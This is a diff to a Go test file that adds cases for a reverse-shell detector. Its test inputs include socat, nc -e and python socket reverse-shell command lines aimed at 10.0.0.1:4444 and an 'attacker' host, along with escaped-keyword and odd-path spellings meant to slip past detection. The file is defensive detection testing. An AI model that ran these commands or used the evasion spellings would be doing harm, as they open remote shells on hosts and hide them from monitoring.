@@ -486,8 +486,14 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "renamed socat with an escaped net keyword", processes: []Process{argvProcess("x", "/tmp/x", `t\cp:10.0.0.1:4444`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with an escaped exec keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", `e\xec:sh`)}, wantCount: 1},
 		{name: "renamed socat with both keywords escaped", processes: []Process{argvProcess("x", "/tmp/x", `t\cp:10.0.0.1:4444`, `e\xec:sh`)}, wantCount: 1},
-		{name: "renamed socat with an escaped system keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", `sys\tem:sh`)}, wantCount: 1},
+		{name: "renamed socat with an escaped system keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", `s\ystem:sh`)}, wantCount: 1},
 		{name: "renamed socat with an escaped udp keyword", processes: []Process{argvProcess("x", "/tmp/x", `u\dp:1.2.3.4:53`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an uppercase-escaped net keyword", processes: []Process{argvProcess("x", "/tmp/x", `\TCP:10.0.0.1:4444`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an uppercase-escaped system keyword", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", `sys\Tem:sh`)}, wantCount: 1},
+		// The line is read lower-cased, so a control-escape spelling socat
+		// itself refuses — \t reads as TAB, not T — alerts too: it cannot be
+		// told from the working \T form, and a missed reverse shell costs more.
+		{name: "renamed socat with a control-escape spelling socat refuses", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", `sys\tem:sh`)}, wantCount: 1},
 		{name: "renamed socat with an escaped keyword and a quote in argv0", processes: []Process{argvProcess("x", `/tmp/x"`, `t\cp:10.0.0.1:4444`, "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with an escaped keyword, command line only", processes: []Process{{PID: 1, User: "1000", Command: `x t\cp:10.0.0.1:4444 e\xec:sh`}}, wantCount: 1},
 		{name: "socat with escaped net and exec keywords", processes: []Process{{PID: 1, User: "1000", Command: `socat t\cp:attacker:4444 e\xec:sh`}}, wantCount: 1},
@@ -496,14 +502,20 @@ func TestDetectReverseShells(t *testing.T) {
 		// An escaped keyword that is not a socat address keyword stays benign.
 		{name: "renamed binary with an escaped non-socat keyword", processes: []Process{argvProcess("x", "/tmp/x", `t\cpSocket:10.0.0.1:4444`, "exec:sh")}, wantCount: 0},
 		{name: "log text naming an escaped socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", `escaped t\cp:10.0.0.1:4444 in config`)}, wantCount: 0},
-		// The collector records argv[0] as one word; a copied or renamed socat
-		// whose path carries a space is the same reverse shell under it.
+		// The collector records argv[0] as one word: a reverse shell under a
+		// path carrying a space or a newline is the same reverse shell under
+		// it, whatever program it is.
 		{name: "renamed socat with a space in its path", processes: []Process{argvProcess("my socat", "/tmp/my socat", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with a space in its path and no process name", processes: []Process{argvProcess("", "/tmp/my socat", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
 		{name: "renamed socat with a space in its path and the EXEC: address first", processes: []Process{argvProcess("my socat", "/tmp/my socat", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
 		{name: "renamed socat with a space in its path and an escaped keyword", processes: []Process{argvProcess("my socat", "/tmp/my socat", `t\cp:10.0.0.1:4444`, "exec:sh")}, wantCount: 1},
 		{name: "socat with a space in its directory", processes: []Process{argvProcess("socat", "/tmp/my socat/socat", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
 		{name: "socat with a space in its directory and no process name", processes: []Process{argvProcess("", "/tmp/my socat/socat", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
+		{name: "nc with a space in its path", processes: []Process{argvProcess("nc", "/tmp/my dir/nc", "-e", "/bin/sh", "10.0.0.1", "4444")}, wantCount: 1},
+		{name: "an interactive shell with a space in its path", processes: []Process{argvProcess("bash", "/tmp/my dir/bash", "-i")}, wantCount: 1},
+		{name: "a python one-liner with a space in its path", processes: []Process{argvProcess("python3", "/tmp/my dir/python3", "-c", `import socket;socket.socket().connect(("10.0.0.1",4444))`)}, wantCount: 1},
+		{name: "a shell payload with a space in the shell path", processes: []Process{argvProcess("sh", "/my dir/sh", "-c", "nc -e /bin/sh 10.0.0.1 4444")}, wantCount: 1},
+		{name: "renamed socat with a newline in its path", processes: []Process{argvProcess("x", "/tmp/my\nx", "tcp:10.0.0.1:4444", "exec:sh")}, wantCount: 1},
 		// A spaced program word is only the program: text that names socat or
 		// an address in another program's arguments stays benign.
 		{name: "a spaced program name naming a socat address", processes: []Process{argvProcess("my tool", "/tmp/my tool", "check tcp:10.0.0.1:4444", "status")}, wantCount: 0},
